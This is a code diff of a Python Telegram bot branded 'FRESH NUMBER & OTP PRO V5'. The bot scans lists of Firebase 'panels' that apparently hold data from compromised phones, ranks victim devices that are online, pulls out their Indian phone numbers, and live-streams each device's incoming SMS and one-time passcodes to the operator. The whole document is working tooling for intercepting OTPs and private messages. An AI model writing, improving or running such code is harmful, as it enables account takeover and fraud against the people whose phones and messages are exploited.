+                f"<b>{i}. [{html.escape(sender)}]</b> <i>({html.escape(dtime)} IST)</i>\n"
                 f"💬 {html.escape(body)}{otp_line}\n"
             )
         out.append("━━━━━━━━━━━━━━━━━━━━━━")
         return "\n".join(out)
 
     async def scan_and_rank_all_devices(self, notify_chat: Optional[int] = None) -> List[Dict[str, Any]]:
-        global IS_SCANNING, LAST_SCAN_TIME, LAST_SCAN_DURATION, RANKED_DEVICES
+        """
+        2-Stage Online-First Scanner:
+        Stage 1: Reads client trees (clients/devices/users) across all non-locked panels -> finds EVERY strictly online device.
+        Stage 2: Concurrently fetches messages/{cid} ONLY for those online devices, drops future timestamps & pinned spam,
+                 extracts verified phone, evaluates custom Sender+Msg / Bigbon filters, and ranks newest-SMS-first!
+        """
+        global IS_SCANNING, LAST_SCAN_TIME, LAST_SCAN_DURATION, ALL_ONLINE_CACHE
         if IS_SCANNING:
             return RANKED_DEVICES
 
         IS_SCANNING = True
         t0 = time.time()
-        add_to_queue("🔍 Multi-root rank sweep start ho raha hai...")
+        add_to_queue("🔍 Online-only rank sweep start ho raha hai...")
         try:
             with DATA_LOCK:
                 panels = list(STORE.get("panels", []))
-                used_snapshot = set(USED_NUMBERS)
-            concurrency = max(50, int(STORE.get("concurrency", 250)))
-            max_devs = max(20, int(STORE.get("max_devs_per_panel", 120)))
-            recency_h = max(1, int(STORE.get("recency_hours", 72)))
-            cutoff_ms = (time.time() * 1000.0) - (recency_h * 3600.0 * 1000.0)
-            sem = asyncio.Semaphore(concurrency)
+            sem = asyncio.Semaphore(max(80, int(STORE.get("concurrency", 250))))
 
-            # 1. Seed from devs.json if exists
-            seeded: List[Dict[str, Any]] = []
-            if os.path.exists(DEVS_FILE):
-                try:
-                    with open(DEVS_FILE, "r", encoding="utf-8", errors="ignore") as f:
-                        cached_devs = json.load(f)
-                    if isinstance(cached_devs, list):
-                        for d in cached_devs:
-                            if not isinstance(d, dict):
-                                continue
-                            p = clean_phone(d.get("phone"))
-                            cid = d.get("cid")
-                            fb = d.get("fb") or d.get("panel")
-                            if p and cid and fb and p not in used_snapshot:
-                                base = fb.rstrip("/")
-                                seeded.append({
-                                    "panel": base,
-                                    "panel_entry": base,
-                                    "cid": str(cid),
-                                    "phone": p,
-                                    "last_msg_ts": int(d.get("last_ts", 0) or 0),
-                                    "sms_count": 10,
-                                })
-                except Exception:
-                    pass
+            alive_panels = 0
+            locked_panels = 0
+            error_panels = 0
+            online_candidates: List[Dict[str, Any]] = []
 
-            async def inspect_panel(panel_entry: str) -> List[Dict[str, Any]]:
+            async def stage1_panel(panel_entry: str):
+                nonlocal alive_panels, locked_panels, error_panels
                 base, key = _parse_panel_entry(panel_entry)
+                if base in LOCKED_PANELS:
+                    locked_panels += 1
+                    return
                 async with sem:
-                    try:
-                        # Discover sms subpath first (messages or sms/inbox)
-                        active_sp = PANEL_SUBPATH_CACHE.get(base)
-                        msg_tree = None
-                        if active_sp:
-                            st, data = await self._fb_get_json(_fb_url(base, f"{active_sp}.json", key, "shallow=true"), 3.0)
-                            if st == 200 and isinstance(data, dict) and data:
-                                msg_tree = data
-                        if msg_tree is None:
-                            for sp in ("messages", "sms", "inbox"):
-                                st, data = await self._fb_get_json(_fb_url(base, f"{sp}.json", key, "shallow=true"), 3.0)
-                                if st == 200 and isinstance(data, dict) and data:
-                                    active_sp = sp
-                                    PANEL_SUBPATH_CACHE[base] = sp
-                                    msg_tree = data
-                                    break
+                    for rk in ("clients", "devices", "users"):
+                        st, data = await self._fb_get_json(_fb_url(base, f"{rk}.json", key), 5.0)
+                        if st == 423 or st == 401:
+                            LOCKED_PANELS.add(base)
+                            locked_panels += 1
+                            return
+                        if st == 200 and isinstance(data, dict) and data:
+                            alive_panels += 1
+                            for cid, dev in data.items():
+                                if isinstance(dev, dict) and _is_online(dev):
+                                    online_candidates.append({
+                                        "panel": base,
+                                        "panel_entry": panel_entry,
+                                        "cid": str(cid),
+                                        "root_key": rk,
+                                        "cdata": dev,
+                                    })
+                            return
+                    error_panels += 1
 
-                        # Also discover client tree if msg_tree absent or to prioritize recent/online cids
-                        cids: List[str] = []
-                        root_hint = "clients"
-                        if isinstance(msg_tree, dict) and msg_tree:
-                            cids = list(msg_tree.keys())
-                        else:
-                            for rk in ROOT_KEYS[:4]:
-                                st, rdata = await self._fb_get_json(_fb_url(base, f"{rk}.json", key, "shallow=true"), 3.0)
-                                if st == 200 and isinstance(rdata, dict) and rdata:
-                                    root_hint = rk
-                                    cids = list(rdata.keys())
-                                    break
+            await asyncio.gather(*[stage1_panel(p) for p in panels], return_exceptions=True)
 
-                        if not cids:
-                            return []
+            STATS["alive_panels"] = alive_panels
+            STATS["locked_panels"] = locked_panels
+            STATS["error_panels"] = error_panels
+            STATS["total_online_raw"] = len(online_candidates)
+            add_to_queue(f"📡 Stage 1: {alive_panels} alive panels, {len(online_candidates)} online devices mile!")
 
-                        target_sp = active_sp or "messages"
+            # Stage 2: Fetch SMS messages for every online device concurrently
+            enriched_online: List[Dict[str, Any]] = []
+            msg_sem = asyncio.Semaphore(max(80, int(STORE.get("concurrency", 250))))
 
-                        async def inspect_cid(cid: str) -> Optional[Dict[str, Any]]:
-                            st, mdata = await self._fb_get_json(_fb_url(base, f"{target_sp}/{cid}.json", key, "shallow=true"), 2.2)
-                            if st == 200 and isinstance(mdata, dict) and mdata:
-                                int_keys = [int(k) for k in mdata.keys() if k.isdigit()]
-                                if int_keys:
-                                    max_ts = max(int_keys)
-                                    if max_ts < 10000000000:
-                                        max_ts *= 1000
-                                    if max_ts >= cutoff_ms:
-                                        return {
-                                            "panel": base,
-                                            "panel_entry": panel_entry,
-                                            "cid": str(cid),
-                                            "sms_subpath": target_sp,
-                                            "root_key": root_hint,
-                                            "last_msg_ts": max_ts,
-                                            "sms_count": len(int_keys),
-                                        }
-                            return None
+            async def stage2_device(cand: Dict[str, Any]):
+                base = cand["panel"]
+                _, key = _parse_panel_entry(cand["panel_entry"])
+                cid = cand["cid"]
+                cdata = cand["cdata"]
+                async with msg_sem:
+                    sp, msgs_raw = await self._detect_sms_subpath_and_messages(base, key, cid, hint=PANEL_SUBPATH_CACHE.get(base))
+                    # Fallback: sometimes messages live embedded inside cdata['messages'] or cdata['sms']
+                    if not msgs_raw and isinstance(cdata, dict):
+                        for emb in ("messages", "sms", "inbox"):
+                            if isinstance(cdata.get(emb), (dict, list)) and cdata.get(emb):
+                                msgs_raw = cdata.get(emb)
+                                sp = f"{cand['root_key']}/{cid}/{emb}"
+                                break
 
-                        dev_results = await asyncio.gather(
-                            *[inspect_cid(str(c)) for c in cids[:max_devs]],
-                            return_exceptions=True
-                        )
-                        return [x for x in dev_results if isinstance(x, dict)]
-                    except Exception:
-                        return []
+                    parsed_msgs = parse_messages_list(msgs_raw, include_future=False) if msgs_raw else []
 
-            res_lists = await asyncio.gather(*[inspect_panel(p) for p in panels], return_exceptions=True)
-            flat: List[Dict[str, Any]] = []
-            for lst in res_lists:
-                if isinstance(lst, list):
-                    flat.extend(lst)
+                    phone = extract_phone_from_client_dict(cdata)
+                    if not phone and msgs_raw:
+                        phone = extract_phone_from_messages(msgs_raw)
+                    if not phone or len(phone) != 10 or phone[0] not in "6789":
+                        return
 
-            combined = flat + seeded
-            seen_keys = set()
-            deduped = []
-            for d in combined:
-                uk = f"{d['panel']}_{d['cid']}"
-                if uk not in seen_keys:
-                    seen_keys.add(uk)
-                    deduped.append(d)
+                    vitality = self._build_vitality(parsed_msgs, cdata)
+                    if not vitality["online"]:
+                        return
 
-            deduped.sort(key=lambda x: x.get("last_msg_ts", 0), reverse=True)
+                    last_ts = parsed_msgs[0][0] if parsed_msgs else 0.0
+                    enriched_online.append({
+                        "panel": base,
+                        "panel_entry": cand["panel_entry"],
+                        "cid": cid,
+                        "phone": phone,
+                        "sms_subpath": sp,
+                        "root_key": cand["root_key"],
+                        "last_msg_ts": last_ts,
+                        "sms_count": len(parsed_msgs),
+                        "vitality": vitality,
+                        "parsed_msgs": parsed_msgs,
+                    })
+
+            await asyncio.gather(*[stage2_device(c) for c in online_candidates], return_exceptions=True)
+
+            # Dedupe by phone keeping newest valid IST last_msg_ts
+            by_phone: Dict[str, Dict[str, Any]] = {}
+            for item in enriched_online:
+                ph = item["phone"]
+                prev = by_phone.get(ph)
+                if prev is None or item["last_msg_ts"] > prev["last_msg_ts"]:
+                    by_phone[ph] = item
+
+            deduped = list(by_phone.values())
+            deduped.sort(key=lambda x: x.get("last_msg_ts", 0.0), reverse=True)
+
             with DATA_LOCK:
-                RANKED_DEVICES = deduped
+                ALL_ONLINE_CACHE = deduped
+            rebuild_filtered_pools_from_cache()
+
             LAST_SCAN_TIME = time.time()
             LAST_SCAN_DURATION = round(LAST_SCAN_TIME - t0, 2)
             STATS["scans_completed"] += 1
-            add_to_queue(f"✅ Sweep done in {LAST_SCAN_DURATION}s — {len(deduped)} active devices ranked!")
+            add_to_queue(
+                f"✅ Sweep {LAST_SCAN_DURATION}s | Online={STATS['total_online_raw']} | "
+                f"LiveReady={STATS['total_live_numbers']} | FilteredOut={STATS['filtered_out']}"
+            )
 
             if notify_chat:
                 safe_send_message(
                     notify_chat,
-                    f"✅ <b>Rank Sweep Complete!</b>\n\n"
-                    f"📂 <b>Panels Scanned:</b> <code>{len(panels)}</code>\n"
-                    f"🏆 <b>Active Devices Ranked:</b> <code>{len(deduped)}</code>\n"
-                    f"⏱ <b>Sweep Time:</b> <code>{LAST_SCAN_DURATION}s</code>",
+                    f"✅ <b>Online Scan &amp; Rank Complete!</b>\n"
+                    f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
+                    f"🟢 <b>Total Live Numbers (Filtered):</b> <code>{STATS['total_live_numbers']}</code>\n"
+                    f"📡 <b>Raw Online Devices:</b> <code>{STATS['total_online_raw']}</code>\n"
+                    f"🧹 <b>Filtered Out:</b> <code>{STATS['filtered_out']}</code> | 🚫 <b>Used Skipped:</b> <code>{len(USED_NUMBERS)}</code>\n"
+                    f"📂 <b>Panels:</b> <code>{alive_panels}</code> Alive / <code>{locked_panels}</code> Locked (423)\n"
+                    f"⏱ <b>Time:</b> <code>{LAST_SCAN_DURATION}s</code>",
                     parse_mode="HTML",
-                    reply_markup=get_main_menu_keyboard()
+                    reply_markup=get_reply_keyboard()
                 )
-            return deduped
+            return RANKED_DEVICES
         finally:
             IS_SCANNING = False
 
@@ -1249,53 +1228,19 @@ class FreshEngine:
         while True:
             try:
                 if STORE.get("auto_prewarm", True):
-                    target_size = max(3, int(STORE.get("prewarm_target", 15)))
                     with DATA_LOCK:
-                        curr_len = len(PREWARMED_QUEUE)
-                        ranked_len = len(RANKED_DEVICES)
                         panels_cnt = len(STORE.get("panels", []))
-
-                    if curr_len < target_size and panels_cnt > 0:
-                        if ranked_len == 0 and not IS_SCANNING:
-                            await self.scan_and_rank_all_devices()
-
-                        # Concurrent batch inspection (10 devices at once!)
-                        while True:
-                            with DATA_LOCK:
-                                if len(PREWARMED_QUEUE) >= target_size or not RANKED_DEVICES:
-                                    break
-                                batch = [RANKED_DEVICES.pop(0) for _ in range(min(10, len(RANKED_DEVICES)))]
-
-                            results = await asyncio.gather(
-                                *[self.inspect_candidate_device(d, enforce_filters=True) for d in batch],
-                                return_exceptions=True
-                            )
-                            added_now = 0
-                            for res in results:
-                                if not isinstance(res, tuple):
-                                    continue
-                                enriched, _ = res
-                                if not enriched:
-                                    continue
-                                with DATA_LOCK:
-                                    if enriched["phone"] in USED_NUMBERS:
-                                        continue
-                                    if any(q["phone"] == enriched["phone"] for q in PREWARMED_QUEUE):
-                                        continue
-                                    if len(PREWARMED_QUEUE) < target_size + 5:
-                                        PREWARMED_QUEUE.append(enriched)
-                                        STATS["prewarmed_total"] += 1
-                                        added_now += 1
-                            if added_now > 0:
-                                add_to_queue(f"⚡ Prewarmed +{added_now} fresh numbers (Buffer: {len(PREWARMED_QUEUE)}/{target_size})")
-                            await asyncio.sleep(0.15)
-
-                await asyncio.sleep(2.5)
+                        cache_empty = len(ALL_ONLINE_CACHE) == 0
+                    # Run initial scan if empty, or periodic refresh every 4 minutes
+                    stale = (LAST_SCAN_TIME == 0.0) or ((time.time() - LAST_SCAN_TIME) > 240.0)
+                    if panels_cnt > 0 and (cache_empty or stale) and not IS_SCANNING:
+                        await self.scan_and_rank_all_devices()
+                await asyncio.sleep(10.0)
             except asyncio.CancelledError:
                 break
             except Exception as e:
                 logger.debug(f"Prewarmer notice: {e}")
-                await asyncio.sleep(4.0)
+                await asyncio.sleep(10.0)
 
     async def stream_device_otps(self, target: Dict[str, Any], tid: str, chat_id: int):
         phone = target["phone"]
@@ -1305,16 +1250,16 @@ class FreshEngine:
         sp_hint = target.get("sms_subpath") or PANEL_SUBPATH_CACHE.get(base) or "messages"
 
         persist_used_number(phone)
+        rebuild_filtered_pools_from_cache()
         seen_mids: Set[str] = set()
 
-        # Seed existing mids
         sp, init_data = await self._detect_sms_subpath_and_messages(base, key, cid, hint=sp_hint)
         if isinstance(init_data, dict):
             seen_mids.update(str(k) for k in init_data.keys())
         elif isinstance(init_data, list):
             seen_mids.update(str(i) for i in range(len(init_data)))
 
-        add_to_queue(f"📡 Live stream ON for +91{phone} (/{sp})")
+        add_to_queue(f"📡 Live stream ON for {phone} (/{sp})")
 
         try:
             while True:
@@ -1324,13 +1269,18 @@ class FreshEngine:
                     continue
 
                 items = data.items() if isinstance(data, dict) else [(str(idx), v) for idx, v in enumerate(data) if v is not None]
+                now_ms = time.time() * 1000.0
                 for mid, mdata in items:
                     mid_s = str(mid)
                     if mid_s in seen_mids:
                         continue
                     seen_mids.add(mid_s)
-                    if not isinstance(mdata, dict):
+                    if mid_s.lower().startswith("zzzz") or not isinstance(mdata, dict):
                         continue
+
+                    ts_ms = get_msg_timestamp_ms(mdata, mid_s, now_ms=now_ms)
+                    if ts_ms <= 0:
+                        continue  # Ignore future/invalid timestamp spam
 
                     txt = str(mdata.get("message") or mdata.get("body") or mdata.get("text") or mdata.get("content") or "").strip()
                     sender = str(mdata.get("sender") or mdata.get("from") or mdata.get("address") or "UNKNOWN").strip()
@@ -1338,75 +1288,48 @@ class FreshEngine:
                         continue
 
                     otp = extract_otp(txt)
-                    now_str = datetime.now().strftime("%I:%M:%S %p")
+                    now_ist = datetime.now(IST).strftime("%I:%M:%S %p IST")
                     STATS["live_sms"] += 1
                     if otp:
                         STATS["live_otps"] += 1
                     if tid in ACTIVE_STREAMS:
                         ACTIVE_STREAMS[tid]["hits"] += 1
 
-                    add_to_queue(f"🔥 LIVE SMS on {phone} [{sender}]: {otp or txt[:32]}")
+                    add_to_queue(f"🔥 LIVE SMS {phone} [{sender}]: {otp or txt[:32]}")
 
                     alert_text = (
                         f"🔥 <b>INCOMING LIVE OTP / SMS!</b>\n"
                         f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-                        f"📱 <b>Phone:</b> <code>{html.escape(phone)}</code> <i>(Tap to Copy)</i>\n"
+                        f"📱 <b>Phone:</b> <code>{html.escape(phone)}</code>\n"
                         f"🏢 <b>Sender:</b> <code>{html.escape(sender)}</code>\n"
-                        f"🕒 <b>Arrived At:</b> <code>{now_str}</code>\n"
+                        f"🕒 <b>Time:</b> <code>{now_ist}</code>\n"
                     )
                     if otp:
                         alert_text += f"\n🔑 <b>LIVE OTP:</b> <code>{html.escape(otp)}</code>\n"
-                    alert_text += (
-                        f"\n💬 <b>Content:</b>\n"
-                        f"<blockquote>{html.escape(txt)}</blockquote>\n"
-                        f"━━━━━━━━━━━━━━━━━━━━━━━━━━━━━"
-                    )
+                    alert_text += f"\n💬 <blockquote>{html.escape(txt)}</blockquote>"
 
                     kb = types.InlineKeyboardMarkup(row_width=2)
                     kb.add(
                         ib("📩 Latest 5 Msg", f"fetch:{tid}", "primary"),
-                        ib("💓 Live Health", f"check:{tid}", "primary")
-                    )
-                    kb.add(
-                        ib("🔄 Next Fresh Number", "extract_fresh", "success"),
-                        ib("⏹ Stop This Stream", f"stop_one:{tid}", "danger")
+                        ib("⏹ Stop Stream", f"stop_one:{tid}", "danger")
                     )
                     safe_send_message(chat_id, alert_text, parse_mode="HTML", reply_markup=kb)
         except asyncio.CancelledError:
-            add_to_queue(f"⏹ Stream stopped for +91{phone}")
+            add_to_queue(f"⏹ Stream stopped: {phone}")
             raise
         finally:
             ACTIVE_STREAMS.pop(tid, None)
 
-    async def lookup_phone_across_panels(self, phone: str) -> Optional[Dict[str, Any]]:
-        # Check Claimed, Prewarmed, Ranked, then devs.json cache
+    async def lookup_phone_across_cache(self, phone: str) -> Optional[Dict[str, Any]]:
         with DATA_LOCK:
-            for pool in (CLAIMED_POOL, PREWARMED_QUEUE, RANKED_DEVICES):
+            for pool in (CLAIMED_POOL, ALL_ONLINE_CACHE, RANKED_DEVICES):
                 for item in pool:
                     if item.get("phone") == phone:
                         return dict(item)
-        if os.path.exists(DEVS_FILE):
-            try:
-                with open(DEVS_FILE, "r", encoding="utf-8", errors="ignore") as f:
-                    cached = json.load(f)
-                if isinstance(cached, list):
-                    for d in cached:
-                        if clean_phone(d.get("phone")) == phone and d.get("cid") and (d.get("fb") or d.get("panel")):
-                            base = str(d.get("fb") or d.get("panel")).rstrip("/")
-                            return {
-                                "panel": base,
-                                "panel_entry": base,
-                                "cid": str(d["cid"]),
-                                "phone": phone,
-                                "last_msg_ts": int(d.get("last_ts", 0) or 0),
-                                "sms_count": 10,
-                            }
-            except Exception:
-                pass
         return None
 
 
-def _run_async(coro, timeout=30):
+def _run_async(coro, timeout=35):
     if ENGINE_LOOP is None:
         raise RuntimeError("Async engine loop not running")
     fut = asyncio.run_coroutine_threadsafe(coro, ENGINE_LOOP)
@@ -1440,20 +1363,28 @@ def start_engine_loop():
     ready.wait(timeout=5)
 
 
-# ─── UI BUILDERS ─────────────────────────────────────────────────────────────
+# ─── REPLY KEYBOARD & UI BUILDERS ────────────────────────────────────────────
 def get_reply_keyboard() -> types.ReplyKeyboardMarkup:
     markup = types.ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
     markup.add(
-        types.KeyboardButton("⚡ Extract Number"),
+        types.KeyboardButton("⚡ Extract Fresh Number"),
+        types.KeyboardButton("📊 Live Rank Top 10")
+    )
+    markup.add(
+        types.KeyboardButton("📋 My Claimed Numbers"),
         types.KeyboardButton("📡 Live Radar")
     )
     markup.add(
         types.KeyboardButton("🎯 Filter Rules"),
-        types.KeyboardButton("📋 Claimed Pool")
+        types.KeyboardButton("🔄 Re-Scan Online")
     )
     markup.add(
-        types.KeyboardButton("➕ Add Panels"),
-        types.KeyboardButton("🏠 Main Menu")
+        types.KeyboardButton("📂 Panels"),
+        types.KeyboardButton("➕ Add Panels")
+    )
+    markup.add(
+        types.KeyboardButton("⚙️ Settings"),
+        types.KeyboardButton("⏹ Stop Streams")
     )
     return markup
 
@@ -1462,8 +1393,6 @@ def get_main_menu_text() -> str:
     with DATA_LOCK:
         panels_cnt = len(STORE.get("panels", []))
         prewarm_cnt = len(PREWARMED_QUEUE)
-        prewarm_target = STORE.get("prewarm_target", 15)
-        ranked_cnt = len(RANKED_DEVICES)
         claimed_cnt = len(CLAIMED_POOL)
         used_cnt = len(USED_NUMBERS)
         bb_on = STORE.get("bigbon_filter", False)
@@ -1471,120 +1400,87 @@ def get_main_menu_text() -> str:
         custom_total = len(STORE.get("custom_filters", []))
 
     streams_cnt = len(ACTIVE_STREAMS)
-    stream_lbl = f"🔥 {streams_cnt} Live Stream(s)" if streams_cnt else "⚪ Idle"
-    scan_lbl = "🔄 Scanning..." if IS_SCANNING else ("🟢 Engine Ready" if prewarm_cnt > 0 or ranked_cnt > 0 else "🟡 Standby")
-    flt_summary = get_active_filters_summary()
+    stream_lbl = f"🔥 {streams_cnt} Active" if streams_cnt else "⚪ Idle"
+    scan_lbl = "🔄 Scanning..." if IS_SCANNING else ("🟢 Online Engine Active" if LAST_SCAN_TIME > 0 else "🟡 Initializing")
+    last_ago = f"{int(time.time() - LAST_SCAN_TIME)}s ago" if LAST_SCAN_TIME > 0 else "Pending"
 
     return (
-        "📱 <b>FRESH NUMBER &amp; OTP PRO V4</b> ⚡\n"
+        "📱 <b>FRESH NUMBER &amp; OTP PRO V5</b> ⚡\n"
         "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        f"⚙️ <b>Engine Status:</b> {scan_lbl}\n"
-        f"⚡ <b>Instant Buffer:</b> <code>{prewarm_cnt}/{prewarm_target} Ready (&lt;50ms)</code>\n"
-        f"🏆 <b>Ranked Pool:</b> <code>{ranked_cnt}</code> | 📂 <b>Panels:</b> <code>{panels_cnt}</code>\n"
-        f"📡 <b>Active Streams:</b> {stream_lbl}\n"
+        f"🟢 <b>TOTAL LIVE NUMBERS:</b> <b>{STATS['total_live_numbers']}</b> <i>(Strict Online &amp; Filtered)</i>\n"
+        f"📡 <b>Raw Online Devices:</b> <code>{STATS['total_online_raw']}</code> | ⚡ <b>Instant Ready:</b> <code>{prewarm_cnt}</code>\n"
+        f"⚙️ <b>Engine:</b> {scan_lbl} <i>(Last: {last_ago}, {LAST_SCAN_DURATION}s)</i>\n"
+        f"📂 <b>Panels:</b> <code>{panels_cnt}</code> (🟢 {STATS['alive_panels']} Alive | 🔒 {STATS['locked_panels']} Locked)\n"
         f"🎯 <b>Filters ({custom_active}/{custom_total} Rules | Bigbon {'ON' if bb_on else 'OFF'}):</b>\n"
-        f"   <i>{flt_summary}</i>\n"
+        f"   <i>{get_active_filters_summary()}</i>\n"
+        f"🔥 <b>Live Streams:</b> {stream_lbl} | 🔑 <b>OTPs:</b> <code>{STATS['live_otps']}</code>\n"
         f"📋 <b>Claimed:</b> <code>{claimed_cnt}</code> | 🚫 <b>Used:</b> <code>{used_cnt}</code> | 🧹 <b>Filtered Out:</b> <code>{STATS['filtered_out']}</code>\n"
         "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n"
-        "👇 <b>Neeche buttons se control karein:</b>\n\n"
-        "💡 <i>Tip: Direct <code>.txt/.json</code> file ya Firebase links bhej kar panels add karein, ya 10-digit number bhej kar direct lookup karein!</i>"
+        "👇 <b>Neeche ReplyKeyboard buttons se use karein (Spam-Free!):</b>\n"
+        "💡 <i>Panels add karne ke liye direct <code>.txt</code> file ya URLs bhejein.</i>"
     )
 
 
 def get_main_menu_keyboard() -> types.InlineKeyboardMarkup:
     kb = types.InlineKeyboardMarkup(row_width=2)
-    with DATA_LOCK:
-        prewarm_cnt = len(PREWARMED_QUEUE)
-        panels_cnt = len(STORE.get("panels", []))
-        claimed_cnt = len(CLAIMED_POOL)
-        used_cnt = len(USED_NUMBERS)
-        custom_active = sum(1 for r in STORE.get("custom_filters", []) if r.get("enabled", True))
-        bb_on = STORE.get("bigbon_filter", False)
-
-    ready_tag = f" ({prewarm_cnt} Ready)" if prewarm_cnt > 0 else ""
     kb.add(
-        ib(f"⚡ Extract Fresh Number{ready_tag}", "extract_fresh", "success"),
-        ib("📡 Live Radar", "live_radar", "primary")
+        ib(f"⚡ Extract ({STATS['total_live_numbers']} Live)", "extract_fresh", "success"),
+        ib("🔄 Refresh Dashboard", "main_menu", "primary")
     )
     kb.add(
-        ib(f"🎯 Filter Rules ({custom_active}{' + BB' if bb_on else ''})", "filter_menu", "primary"),
-        ib(f"📋 Claimed Pool ({claimed_cnt})", "menu_claimed", "primary")
+        ib("🎯 Filter Rules", "filter_menu", "primary"),
+        ib("🔄 Re-Scan Online", "rescan_now", "primary")
     )
-    kb.add(
-        ib("➕ Add Panel / File", "add_panel", "success"),
-        ib(f"📂 Panels ({panels_cnt})", "view_panels", "primary")
-    )
-    kb.add(
-        ib("🏆 Live Rank Top 10", "live_rank", "primary"),
-        ib("🔄 Re-Scan Now", "rescan_now", "success")
-    )
-    if ACTIVE_STREAMS:
-        kb.add(
-            ib(f"⏹ Stop Streams ({len(ACTIVE_STREAMS)})", "stop_all_streams", "danger"),
-            ib("⚙️ Engine Settings", "settings_menu", "primary")
-        )
-    else:
-        kb.add(
-            ib("⚙️ Engine Settings", "settings_menu", "primary"),
-            ib(f"🗑 Clear Used ({used_cnt})", "clear_used", "danger")
-        )
     return kb
 
 
-def send_or_edit_main_menu(chat_id: int, message_id: Optional[int] = None):
-    safe_edit_or_send(chat_id, message_id, get_main_menu_text(), reply_markup=get_main_menu_keyboard())
+def send_dashboard(chat_id: int, message_id: Optional[int] = None, attach_reply_kb: bool = False):
+    global DASHBOARD_MSG_ID
+    if attach_reply_kb:
+        res = safe_send_message(chat_id, get_main_menu_text(), parse_mode="HTML", reply_markup=get_reply_keyboard())
+        if res:
+            DASHBOARD_MSG_ID = res.message_id
+        return res
+    res = safe_edit_or_send(chat_id, message_id, get_main_menu_text(), reply_markup=get_main_menu_keyboard())
+    if res:
+        DASHBOARD_MSG_ID = res.message_id
+    return res
 
 
 def generate_live_radar_text() -> str:
     with DATA_LOCK:
         panels_cnt = len(STORE.get("panels", []))
         prewarm_cnt = len(PREWARMED_QUEUE)
-        prewarm_target = STORE.get("prewarm_target", 15)
-        ranked_cnt = len(RANKED_DEVICES)
         used_cnt = len(USED_NUMBERS)
 
     with LIVE_LOCK:
         logs = list(LIVE_QUEUE[-8:])
-    log_text = "\n".join(html.escape(l) for l in logs) if logs else "⚡ Engine ready, pre-warming fresh numbers..."
+    log_text = "\n".join(html.escape(l) for l in logs) if logs else "⚡ Engine active..."
 
     stream_lines = []
     for tid, sinfo in list(ACTIVE_STREAMS.items())[:5]:
         t = sinfo["target"]
         age = int(time.time() - sinfo["started_at"])
         stream_lines.append(f"• <code>{html.escape(t['phone'])}</code> ({sinfo['hits']} hits, {age}s)")
-    stream_block = "\n".join(stream_lines) if stream_lines else "<i>No active OTP stream running</i>"
+    stream_block = "\n".join(stream_lines) if stream_lines else "<i>No active OTP stream</i>"
 
     return (
         "┏━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┓\n"
-        "   📡 <b>FRESH OTP LIVE RADAR PRO</b> ⚡\n"
+        "   📡 <b>FRESH OTP LIVE RADAR</b> ⚡\n"
         "┗━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┛\n"
-        f"• ⚡ <b>Instant Buffer:</b> <code>{prewarm_cnt}/{prewarm_target}</code> | 🏆 <b>Ranked:</b> <code>{ranked_cnt}</code>\n"
-        f"• 📂 <b>Panels:</b> <code>{panels_cnt}</code> | ⏱ <b>Last Sweep:</b> <code>{LAST_SCAN_DURATION}s</code>\n"
-        f"• 📱 <b>Dispensed:</b> <code>{STATS['dispensed']}</code> | 🧹 <b>Filtered Out:</b> <code>{STATS['filtered_out']}</code>\n"
-        f"• 🔑 <b>Live OTPs:</b> <b>{STATS['live_otps']}</b> | 💬 <b>SMS:</b> <code>{STATS['live_sms']}</code> | 🚫 <b>Used:</b> <code>{used_cnt}</code>\n"
-        f"• 🎯 <b>Active Filters:</b> <i>{get_active_filters_summary()}</i>\n\n"
+        f"• 🟢 <b>Total Live Numbers:</b> <b>{STATS['total_live_numbers']}</b> (Online: <code>{STATS['total_online_raw']}</code>)\n"
+        f"• ⚡ <b>Instant Ready:</b> <code>{prewarm_cnt}</code> | 🧹 <b>Filtered Out:</b> <code>{STATS['filtered_out']}</code>\n"
+        f"• 📂 <b>Panels:</b> <code>{panels_cnt}</code> (🟢 {STATS['alive_panels']} | 🔒 {STATS['locked_panels']}) | ⏱ <code>{LAST_SCAN_DURATION}s</code>\n"
+        f"• 📱 <b>Dispensed:</b> <code>{STATS['dispensed']}</code> | 🔑 <b>OTPs:</b> <b>{STATS['live_otps']}</b> | 🚫 <b>Used:</b> <code>{used_cnt}</code>\n"
+        f"• 🎯 <b>Filters:</b> <i>{get_active_filters_summary()}</i>\n\n"
         f"📡 <b>ACTIVE STREAMS ({len(ACTIVE_STREAMS)}):</b>\n{stream_block}\n\n"
-        f"📋 <b>LIVE ENGINE LOGS:</b>\n"
-        f"<blockquote>{log_text}</blockquote>"
+        f"📋 <b>ENGINE LOGS:</b>\n<blockquote>{log_text}</blockquote>"
     )
 
 
 def send_live_radar_message(chat_id: int, message_id: Optional[int] = None):
     kb = types.InlineKeyboardMarkup(row_width=2)
-    kb.add(
-        ib("⚡ Extract Number", "extract_fresh", "success"),
-        ib("🔄 Refresh Radar", "live_radar", "primary")
-    )
-    if ACTIVE_STREAMS:
-        kb.add(
-            ib("⏹ Stop All Streams", "stop_all_streams", "danger"),
-            ib("🏠 Main Menu", "main_menu", "primary")
-        )
-    else:
-        kb.add(
-            ib("🎯 Filter Rules", "filter_menu", "primary"),
-            ib("🏠 Main Menu", "main_menu", "primary")
-        )
+    kb.add(ib("🔄 Refresh Radar", "live_radar", "primary"), ib("🏠 Dashboard", "main_menu", "primary"))
     safe_edit_or_send(chat_id, message_id, generate_live_radar_text(), reply_markup=kb)
 
 
@@ -1596,8 +1492,8 @@ def send_filter_menu_message(chat_id: int, message_id: Optional[int] = None):
     lines = [
         "🎯 <b>SENDER &amp; MESSAGE FILTER ENGINE</b>",
         "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━",
-        f"🟢 <b>Bigbon Preset (7D BGCity Exclude):</b> {'🟢 ON' if bb_on else '⚪ OFF'}",
-        f"📋 <b>Custom Rules:</b> <code>{len(rules)}</code> | 🧹 <b>Blocked Total:</b> <code>{STATS['filtered_out']}</code>",
+        f"🟢 <b>Total Live Passing Numbers:</b> <b>{STATS['total_live_numbers']}</b> / <code>{STATS['total_online_raw']}</code>",
+        f"🎯 <b>Bigbon 7D Exclude:</b> {'🟢 ON' if bb_on else '⚪ OFF'} | 🧹 <b>Blocked:</b> <code>{STATS['filtered_out']}</code>",
         "━━━━━━━━━━━━━━━━━━━━━━━━━━━━━\n",
     ]
     if rules:
